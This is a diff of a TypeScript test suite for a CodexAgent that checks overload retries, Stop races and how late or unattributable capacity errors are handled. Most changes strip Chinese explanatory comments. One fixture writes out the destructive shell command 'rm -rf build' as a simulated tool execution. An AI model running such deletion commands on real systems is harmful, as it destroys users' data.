         const host = installFakeHost(agent, (method) => {
           if (method === Method.TurnStart) {
             turnStarts += 1;
-            // 第一次正常返回；重投那次挂住，制造"RPC 在途"窗口。
             return turnStarts === 1 ? { turn: { id: 'turn-1' } } : retryStart.promise;
           }
           if (method === Method.TurnInterrupt) return {};
@@ -12820,16 +14333,13 @@ describe('CodexAgent MCP thread context hooks', () => {
           error: { message: CAPACITY_MESSAGE },
         });
 
-        // 退避到点 → 重投 RPC 发出并挂住。
         await vi.advanceTimersByTimeAsync(3_000);
         expect(turnStarts).toBe(2);
 
-        // 此刻用户点 Stop，然后 server 才回包。
         await handle.abort?.();
         retryStart.resolve({ turn: { id: 'turn-late' } });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 迟到的 turn 必须被 interrupt，而不是被激活。
         expect(
           host.request.mock.calls.some(
             ([method, params]) =>
@@ -12846,9 +14356,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('reports the session as busy while an overload retry is pending', async () => {
-      // Session.send() 用 isTurnRunning() 做并发守卫。退避窗口里若报 idle，新的
-      // send 会被接受，而 send() 开头的 cancelOverloadRetry 会静默丢掉原消息
-      // （review #844 P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -12870,7 +14377,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // app-server 侧已经没有活着的 turn，但这一轮逻辑上没结束。
         expect(handle.getCurrentTurnId?.()).toBeNull();
         expect(handle.isTurnRunning?.()).toBe(true);
 
@@ -12881,9 +14387,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('closes the logical turn when Stop lands during the backoff', async () => {
-      // 退避窗口里 server 侧没有 turn 可 interrupt，但上层（SessionTurnActivityTracker /
-      // Codex coordinator / hook runner）都在等一个终态事件才释放派发闩。不发会让
-      // 会话永久忙、后续消息无法派发（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -12924,7 +14427,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         expect(
           events.some((e) => e.type === 'status' && (e.data as { isRunning?: boolean }).isRunning === false),
         ).toBe(true);
-        // 计时器已废：不得再发出重投。
         await vi.advanceTimersByTimeAsync(40_000);
         expect(turnStartCount(host)).toBe(1);
 
@@ -12987,9 +14489,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('drops a pending retry when the original turn/start ultimately fails', async () => {
-      // 容量通知可能先于原始 turn/start 响应到达（协议允许的乱序），此时重投计时器
-      // 已排上。原始请求随后终失败会推 terminal error + Done，若不废掉重投，计时器
-      // 到点会重投一条已判失败的消息（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13010,7 +14509,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         const sendPromise = handle.send({ type: 'user', content: 'hello' });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 容量错误抢在 turn/start 响应之前到达 → 排上重投计时器。
         const handlers = host.getThreadHandlers();
         if (!handlers?.error) throw new Error('expected error handler');
         handlers.error({
@@ -13021,12 +14519,10 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 原始请求终失败。
         firstStart.reject(new Error('transport dropped'));
         await sendPromise;
         await vi.advanceTimersByTimeAsync(40_000);
 
-        // 重投必须被废掉，不能再发一次 turn/start。
         expect(turnStarts).toBe(1);
 
         await handle.close();
@@ -13036,8 +14532,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('defers a capacity failure that arrives while the retry RPC is in flight', async () => {
-      // inFlight 守卫不能用「判死逻辑 turn」来防重复请求：那样 translator 会报终态、
-      // UI 收口，而在途那次 RPC 随后还可能成功激活 turn（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13075,8 +14569,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         const before = events.length;
 
-        // 在途期间再来一条容量错误。turnId 非空才会走到 inFlight 守卫：空 turnId
-        // 在这个状态下（isTurnInFlight 为 false）会先被既有的 stale 判定挡掉。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-inflight',
@@ -13085,7 +14577,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 必须仍是非终止（延后给在途那次），不得判死。
         const after = events.slice(before).filter((e) => e.type === 'error');
         expect(after).toHaveLength(1);
         expect(after[0].data).toMatchObject({ isTerminal: false, willRetry: true });
@@ -13099,9 +14590,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('reschedules a capacity failure that was deferred while the RPC was in flight', async () => {
-      // 延后本身不够：那条失败的 turn 会被落墓碑，响应因此拒绝激活，finally 又清掉
-      // inFlight —— 没有计时器也没有终态事件，逻辑 send 会永久悬空
-      // （review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13132,9 +14620,8 @@ describe('CodexAgent MCP thread context hooks', () => {
           error: { message: CAPACITY_MESSAGE },
         });
         await vi.advanceTimersByTimeAsync(3_000);
-        expect(turnStarts).toBe(2); // 第一次重投，RPC 挂住
+        expect(turnStarts).toBe(2);
 
-        // 在途期间新 turn 也撞容量 → 当时只被延后（不排计时器、不收口）。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-inflight',
@@ -13144,13 +14631,11 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(2);
 
-        // RPC 回来（该 turn 已被落墓碑，不会激活）→ finally 必须补排。
         retryStart.resolve({ turn: { id: 'turn-inflight' } });
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.()).toBeNull();
         await vi.advanceTimersByTimeAsync(10_000);
 
-        // 补排生效：又发出一次 turn/start，逻辑 send 没有悬空。
         expect(turnStarts).toBe(3);
 
         await handle.close();
@@ -13160,9 +14645,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('resets the output guard on a new send even if turnStarted has not arrived yet', async () => {
-      // 产出标记原本只在 turnStarted 里清。新 turn 的响应与容量错误都可能先于它的
-      // turnStarted 到达(本文件多处支持这种乱序), 那时读到的是**上一个 turn** 的产出
-      // 状态 → 一次本来安全的自动重投被判成"有产出, 不重投"(review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13173,7 +14655,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           workingDir: '/repo',
         });
 
-        // 第一轮：turn 有产出并正常结束 → currentTurnProducedOutput 被置 true。
         await handle.send({ type: 'user', content: 'first' });
         const handlers = host.getThreadHandlers();
         if (!handlers?.error) throw new Error('expected error handler');
@@ -13186,7 +14667,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         handlers.turnCompleted({ turn: { id: 'turn-1' } });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 第二轮：容量错误在它的 turnStarted 之前就到（乱序），且本轮零产出。
         await handle.send({ type: 'user', content: 'second' });
         expect(turnStartCount(host)).toBe(2);
         handlers.error({
@@ -13197,7 +14677,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(3_000);
 
-        // 重投必须照常发生（不被上一轮的产出标记误挡）。
         expect(turnStartCount(host)).toBe(3);
 
         await handle.close();
@@ -13206,16 +14685,7 @@ describe('CodexAgent MCP thread context hooks', () => {
       }
     });
 
-    // 注: 曾有一条 'does not settle twice when two stopped sends both have pending start
-    // RPCs' 的用例, 覆盖"两轮 send 各自被 Stop 且两个 RPC 都在飞时, 后一次 Stop 覆盖前一次
-    // 的收口标记"。第二十五轮把"空 id 容量拒绝在无法归属时不接管"落地后, 那个场景不再可达:
-    // 第一轮的 RPC 还在飞时, 第二轮拿不到挂起重投, Stop 也就不会为它推终态。per-request 的
-    // 收口标记(inFlightStarts[*].terminalSettled)本身仍由下面那条单轮用例把住; 与其把用例
-    // 拧成一个够不着的形状, 不如把这段来历记在这里。
     it('does not discard the next send retry state when the stopped send fails', async () => {
-      // Stop 之后下一轮 send 可能已经装上了自己的 overloadRetry。旧 send 的失败尾巴若无条件
-      // discardOverloadRetry, 会把它连同它记账的延后失败一起清掉 —— 那一轮既不重投也不收口
-      // (review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13250,7 +14720,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 下一轮 send 接管并装上自己的重投状态(它的 turn 被容量拒绝)。
         await handle.send({ type: 'user', content: 'second' });
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(2);
@@ -13262,12 +14731,10 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 旧 send 的 RPC 现在才失败 —— 不得把新一轮的重投状态清掉。
         firstStart.reject(new Error('turn/start timed out'));
         await firstSend.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
 
-        // 新一轮的重投照常发生。
         await vi.advanceTimersByTimeAsync(10_000);
         expect(turnStarts).toBe(3);
 
@@ -13278,9 +14745,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not settle twice when Stop is followed by the start RPC rejecting', async () => {
-      // Stop 已经推过 terminal error + Done。旧 RPC 随后 reject 时若照常按 finalErr 再推
-      // 一组, 取消会被改报成"启动失败", 且 coordinator / 活动状态 / goal 对同一个 turn
-      // 收口两次(review #844 greptile P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13317,12 +14781,10 @@ describe('CodexAgent MCP thread context hooks', () => {
 
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
-        // Stop 自己推了一组终态。
         expect(
           events.slice(before).filter((e) => e.type === 'error' && e.data?.isTerminal === true),
         ).toHaveLength(1);
 
-        // 旧 RPC 现在才失败 —— 不得再推第二组。
         firstStart.reject(new Error('turn/start timed out'));
         await sending.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
@@ -13330,7 +14792,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           .slice(before)
           .filter((e) => e.type === 'error' && e.data?.isTerminal === true);
         expect(terminal).toHaveLength(1);
-        // 而且那一条仍是"已停止", 不能被改述成 turn/start 失败。
         expect(String((terminal[0].data as { message?: string }).message)).toContain('stopped');
 
         await handle.close();
@@ -13340,9 +14801,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not let a late turnStarted revive a quarantined start after Stop', async () => {
-      // 隔离只标了登记表, 而 turnStarted handler 只看 turnStartFailedWithoutTurnId ——
-      // 迟到的 started 会把这个"已判定不许运行"的 turn 激活, 工具在 Stop 之后继续跑
-      // (review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13372,7 +14830,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
 
-        // Stop 之后、响应之前才到的 turnStarted。
         handlers.turnStarted({ turn: { id: 'turn-late' } });
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.()).toBeNull();
@@ -13381,7 +14838,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         firstStart.reject(new Error('turn/start timed out'));
         await sending.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
-        // 会话不得被这条迟到的 started 拉回 running。
         expect(handle.getCurrentTurnId?.()).toBeNull();
         expect(handle.isTurnRunning?.()).toBe(false);
 
@@ -13392,9 +14848,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not let a stopped send kill the next send active turn on failure cleanup', async () => {
-      // Stop 放行了下一轮 send, 它已经激活自己的 turn; 旧 send 的 RPC 随后 reject 时,
-      // 失败清理若无条件把 currentTurnId 当自己的孤儿收掉, 就会墓碑 + interrupt 一个
-      // **合法在跑**的新 turn(review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13429,12 +14882,10 @@ describe('CodexAgent MCP thread context hooks', () => {
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 下一轮 send 接管会话并激活自己的 turn。
         await handle.send({ type: 'user', content: 'second' });
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.()).toBe('turn-2');
 
-        // 旧 send 的 RPC 现在才失败 —— 不得动新 turn。
         firstStart.reject(new Error('turn/start timed out'));
         await firstSend.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
@@ -13454,10 +14905,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('ignores an unattributable id-less capacity error instead of settling the new send', async () => {
-      // 无法归属时"不接管"还不够: 若让它照常走终态, 就是拿别人的错误把当前这一轮判死, 而
-      // 那一轮的响应随后照样被激活 —— UI 已收口、工具还在跑(review #844 codex P1)。
-      // 安全做法是当 stale 丢掉: 真属于某个 turn 的话, server 会为那个 turn 发权威的
-      // turn/completed(failed)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13484,7 +14931,6 @@ describe('CodexAgent MCP thread context hooks', () => {
 
         const handlers = host.getThreadHandlers();
         if (!handlers?.error) throw new Error('expected error handler');
-        // 第一轮: 空 id 容量拒绝(此时只有它在飞, 归属唯一)+ Stop。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -13506,7 +14952,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         const before = events.length;
 
-        // 两个 start 在飞时再来一条空 id 容量拒绝 → 无法归属 → 必须整条忽略。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -13516,7 +14961,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         expect(events.slice(before).filter((e) => e.type === 'error')).toHaveLength(0);
 
-        // 新一轮照常活下来。
         secondStart.resolve({ turn: { id: 'turn-second' } });
         await secondSend;
         await vi.advanceTimersByTimeAsync(0);
@@ -13534,14 +14978,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not drop the next send deferred failure when the stopped send settles', async () => {
-      // 被取消的旧 send 的 finally 会把**当前**(属于新 send 的)重投状态传给补排函数。
-      // 补排此前一进函数就清掉延后标记, 任一 early return 都会把新 send 的延后失败丢掉
-      // (review #844 greptile P1)。
-      //
-      // 如实标注: 这条用例在修复前后**都通过** —— 可达的那条路(还有 start 在飞)在上一轮
-      // 已经加了"把标记放回去"的补救, 所以它拦不住本轮这个更根本的形状问题。留着是当不变量
-      // 锁("新一轮的重投必须照常发生"), 不作为本轮修复的证据。本轮的修法是把"没真正接手
-      // 就不清标记"变成结构性保证, 而不是逐个 early return 打补丁。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13576,8 +15012,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 新一轮接管并激活自己的 turn, 然后它自己的 turn 被容量拒绝 → 因旧 RPC 仍在飞
-        // 而只被记账(延后)。
         await handle.send({ type: 'user', content: 'second' });
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(2);
@@ -13589,12 +15023,10 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 旧 RPC 现在才失败: 它的 finally 不得把新一轮的延后失败丢掉。
         firstStart.reject(new Error('turn/start timed out'));
         await firstSend.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(10_000);
 
-        // 新一轮的重投照常发生。
         expect(turnStarts).toBe(3);
 
         await handle.close();
@@ -13604,11 +15036,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('keeps the next send buffered turn alive when the stopped start finally rejects', async () => {
-      // Stop 会武装孤儿守卫, 于是下一轮 send 的 turnStarted 也先进**会话级共享**的缓冲集
-      // 等对账。被 Stop 的旧 turn/start 随后失败时, 隔离流程曾无条件把整个缓冲集坐实成
-      // 孤儿(墓碑 + interrupt + 清空) —— 连新一轮那条合法的 started 一起清掉, 它的
-      // turn/start 响应因此拒绝激活, 那一轮既没有活跃 turn 也没有终态, 永久卡 generating。
-      // ownsSession 守卫拦不住这条: 它只护 currentTurnId(review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13635,7 +15062,6 @@ describe('CodexAgent MCP thread context hooks', () => {
 
         const handlers = host.getThreadHandlers();
         if (!handlers?.error || !handlers.turnStarted) throw new Error('expected handlers');
-        // 第一轮: 空 id 容量拒绝 → 挂起重投; Stop → 武装孤儿守卫(旧 RPC 仍在飞)。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -13646,20 +15072,17 @@ describe('CodexAgent MCP thread context hooks', () => {
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 第二轮放行, 它的 turnStarted 先于自己的响应到达 → 归属不明 → 进缓冲。
         const secondSend = handle.send({ type: 'user', content: 'second' });
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(2);
         handlers.turnStarted({ turn: { id: 'turn-second' } });
         await vi.advanceTimersByTimeAsync(0);
-        expect(handle.getCurrentTurnId?.() ?? null).toBeNull(); // 仍在缓冲, 尚未激活
+        expect(handle.getCurrentTurnId?.() ?? null).toBeNull();
 
-        // 旧 RPC 现在才失败: 它的隔离不得动新一轮那条缓冲中的 started。
         firstStart.reject(new Error('turn/start timed out'));
         await firstSend.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
 
-        // 新一轮的响应回来 → 对账放行 → 正常激活。
         secondStart.resolve({ turn: { id: 'turn-second' } });
         await secondSend;
         await vi.advanceTimersByTimeAsync(0);
@@ -13673,12 +15096,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('ignores a late id-less capacity error while a foreign start is still pending', async () => {
-      // Stop 留下的旧 turn/start 仍在飞, 新一轮已经激活了自己的 turn。这时旧请求那边迟到的
-      // **空 id** 容量拒绝会因为"有 turn 在跑"被认在活跃 turn 头上, scheduleOverloadRetry
-      // 于是拿 currentTurnId 当死 turn: 一个正常在跑的 turn 被落墓碑、它的输入被重放, 而
-      // server 侧那个 turn 还在跑 —— 副作用执行两遍(review #844 codex P1)。
-      // 既有的 inFlightStarts.size > 1 守卫拦不住: deadTurnId 走了 currentTurnId 兜底、非空,
-      // 且登记表里只剩那一个陌生 start。判据改成"活跃 turn 的归属方之外还有 start 在飞"。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13713,7 +15130,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 新一轮的 start 立即回包 → 它的 turn 正常激活(登记表里此后只剩被 Stop 那个旧 start)。
         await handle.send({ type: 'user', content: 'second' });
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(2);
@@ -13726,7 +15142,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         const before = events.length;
 
-        // 旧请求那边迟到的空 id 容量拒绝: 无法归属 → 整条忽略, 不得动新一轮的 turn。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -13735,7 +15150,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(40_000);
         expect(handle.getCurrentTurnId?.()).toBe('turn-2');
-        // 没有重投(不得重放新一轮的输入), 也没有把这一轮判死。
         expect(turnStarts).toBe(2);
         expect(events.slice(before)).toHaveLength(0);
 
@@ -13751,10 +15165,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not let a stopped orphan turn buffered output block the next send retry', async () => {
-      // 产出标记曾是**会话级标量**: 被 Stop 的旧 start 带着缓冲事件回包时(那要按"有产出"
-      // 处理, 因为 daemon 那边命令早跑了), 标量写的是当前这一轮的账 —— 而新一轮的
-      // turnStarted 进过缓冲, 不会把它清掉, 于是新消息一次本来安全的零产出容量重投被误判
-      // 成"有产出, 不重投", 自动重试静默失效(review #844 codex P1)。改为按 turn id 记账。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13796,21 +15206,17 @@ describe('CodexAgent MCP thread context hooks', () => {
         const secondSend = handle.send({ type: 'user', content: 'second' });
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(2);
-        // 新一轮的 started 归属不明 → 进缓冲。
         handlers.turnStarted({ turn: { id: 'turn-b' } });
-        // 被 Stop 那个 turn 在 server 上真的跑过命令, 事件同样先进缓冲(id 我们还不知道)。
         handlers.itemStarted({
           turnId: 'turn-stopped',
           item: { id: 'item-1', type: 'commandExecution', command: 'rm -rf build' },
         } as never);
         await vi.advanceTimersByTimeAsync(0);
 
-        // 旧 RPC 回包 → 认领这具尸体, 它有缓冲事件 → 按"有产出"记账(记在 turn-stopped 上)。
         firstStart.resolve({ turn: { id: 'turn-stopped' } });
         await firstSend.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
 
-        // 新一轮激活自己的 turn。
         secondStart.resolve({ turn: { id: 'turn-b' } });
         await secondSend;
         await vi.advanceTimersByTimeAsync(0);
@@ -13821,10 +15227,8 @@ describe('CodexAgent MCP thread context hooks', () => {
           for await (const event of handle.events()) events.push(event);
         })();
         await vi.advanceTimersByTimeAsync(0);
-        // 基线: 队列里已有被 Stop 那一轮的终态事件, 只看这条容量错误之后新增的。
         const before = events.length;
 
-        // 新一轮自己零产出撞容量 → 必须照常自动重投(不得被孤儿的账拖累)。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-b',
@@ -13835,7 +15239,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         expect(turnStarts).toBe(3);
         const added = events.slice(before);
         expect(added.filter((e) => e.type === 'error' && e.data.isTerminal)).toHaveLength(0);
-        // 透出的是非终止的重试进度横幅。
         expect(added.filter((e) => e.type === 'error' && !e.data.isTerminal).length).toBeGreaterThan(0);
 
         await handle.close();
@@ -13845,11 +15248,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('keeps the next send buffered turn alive when the stopped start finally resolves', async () => {
-      // 与"旧 start 最终 reject"同源的另一半: 被 Stop 的旧 turn/start 若是**resolve**回来,
-      // 它照样走 handleTurnStartResp 的对账循环 —— 循环把"不是我的 id"一律坐实成孤儿, 于是
-      // 把下一轮 send 那条合法的缓冲 started 落墓碑 + interrupt, 它自己的响应随后拒绝激活,
-      // 那一轮永久卡 generating(review #844 codex P1)。
-      // 判据统一为"没有别的 start 在飞时才算权威对账者"。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13893,12 +15291,9 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.() ?? null).toBeNull();
 
-        // 旧 RPC 现在才**成功**回包(server 早就接受了它, 只是响应慢)。它带回的是自己的
-        // turn id, 不得据此把新一轮那条缓冲 started 判成孤儿。
         firstStart.resolve({ turn: { id: 'turn-stopped' } });
         await firstSend.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
-        // 被 Stop 的那个 turn 自己照旧不许活。
         expect(handle.getCurrentTurnId?.() ?? null).not.toBe('turn-stopped');
 
         secondStart.resolve({ turn: { id: 'turn-second' } });
@@ -13914,10 +15309,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not treat buffered control events as produced output when adopting a dead turn', async () => {
-      // 认领"空 id 容量拒绝"指向的死 turn 时, 判"它有没有产出"曾用**队列非空**当证据。
-      // 但队列里 turn/completed、userMessage echo、tokenUsage 都算一条 —— 一次真正零产出的
-      // 容量拒绝于是被误判成"已有产出, 不重投", 对用户报硬失败, 而那一轮什么副作用都没发生
-      // (review #844 codex P1)。判据要与非缓冲路径一致, 走 itemRepresentsModelWork。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13948,7 +15339,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         })();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 空 id 容量拒绝落在 turn/start 还在飞的窗口里 → 记账延后 + 隔离这次 start。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -13958,14 +15348,12 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(1);
 
-        // 随后到达的只是 SDK 的 userMessage echo(不是模型产出), 归属未定 → 进缓冲。
         handlers.itemStarted({
           turnId: 'turn-1',
           item: { id: 'item-echo', type: 'userMessage', text: 'hello' },
         } as never);
         await vi.advanceTimersByTimeAsync(0);
 
-        // 响应回来 → 认领这具尸体。缓冲里只有 echo, 不算产出 → 补排照常重投。
         firstStart.resolve({ turn: { id: 'turn-1' } });
         await send.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(40_000);
@@ -13980,11 +15368,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('ignores an id-less capacity error once the active turn is past admission', async () => {
-      // 空 turnId 这个形状的含义是"server 还没能告诉你是哪个 turn"——即容量在 admission 阶段
-      // 被拒。活跃 turn 的 turn/start 若已回包, 它早过了 admission, 之后真为它发的容量错误
-      // 一定带得上 turnId。所以此时的空 id 通知只可能来自别处(典型: 被 Stop 的旧 send, 它的
-      // turn id 我们从没学到), 认在活跃 turn 头上就会把一个正常在跑的 turn 落墓碑并重放它的
-      // 输入(review #844 codex/greptile P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -13996,7 +15379,7 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await handle.send({ type: 'user', content: 'hello' });
         expect(turnStartCount(host)).toBe(1);
-        expect(handle.getCurrentTurnId?.()).toBe('turn-1'); // 已回包 = 过了 admission
+        expect(handle.getCurrentTurnId?.()).toBe('turn-1');
 
         const handlers = host.getThreadHandlers();
         if (!handlers?.error) throw new Error('expected error handler');
@@ -14007,7 +15390,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         const before = events.length;
 
-        // 迟到的空 id 容量拒绝(来自别处)→ 必须整条忽略。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -14016,13 +15398,11 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(40_000);
 
-        // 活跃 turn 照常活着; 既不重投也不收口。
         expect(handle.getCurrentTurnId?.()).toBe('turn-1');
         expect(handle.isTurnRunning?.()).toBe(true);
         expect(turnStartCount(host)).toBe(1);
         expect(events.slice(before)).toHaveLength(0);
 
-        // 带 turnId 的容量拒绝仍照常接管(没有把正常路径一起收紧)。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-1',
@@ -14039,10 +15419,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('quarantines the pending start when declining a capacity failure for a cancelled send', async () => {
-      // "已取消 → 不接管"不等于什么都不用做: 在飞的 start 必须一起隔离。这条错误随后走终态
-      // 路径, 而在飞那次 RPC 若 resolve, 取消边界会在 quarantineTurnsAfterStartFailure 之前
-      // 就把异常抛出去 —— 迟到的 turnStarted 于是既没有隔离也没有墓碑, 会把这个已被取消的
-      // turn 激活并执行工具(review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -14079,7 +15455,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         controller.abort();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 空 id 容量拒绝 → 因已取消而不接管, 但必须顺手隔离在飞的 start。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -14088,14 +15463,12 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 响应回来: 隔离生效 → 落墓碑 + 补 interrupt, 不得激活。
         firstStart.resolve({ turn: { id: 'turn-1' } });
         await send.catch(() => undefined);
         await vi.advanceTimersByTimeAsync(0);
         expect(interrupted).toContain('turn-1');
         expect(handle.getCurrentTurnId?.() ?? null).toBeNull();
 
-        // 迟到的 turnStarted 同样不得把它激活。
         handlers.turnStarted({ turn: { id: 'turn-1' } });
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.() ?? null).toBeNull();
@@ -14108,11 +15481,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not settle twice when the cancelled send pending start finally rejects', async () => {
-      // 上一条只覆盖了"在飞 RPC 最终 resolve"那条尾巴。**reject** 那条尾巴还需要一份收口记账:
-      // 取消分支已经把这条错误以终态形式发出去了, 若不同时记 terminalSettled, finalErr 分支
-      // 看到 initialStartSettledByCancel 为 false 会再推一组 terminal error + Done —— 同一轮
-      // 收口两次, 而事件不带 send 世代, 期间若已有新一轮 send, 这份过期收口会落到它头上
-      // (review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -14151,7 +15519,6 @@ describe('CodexAgent MCP thread context hooks', () => {
 
         controller.abort();
         await vi.advanceTimersByTimeAsync(0);
-        // 空 id 容量拒绝 → 已取消, 不接管 → 这条错误自己以终态发出(恰好一条)。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -14164,7 +15531,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         );
         expect(afterCapacity).toHaveLength(1);
 
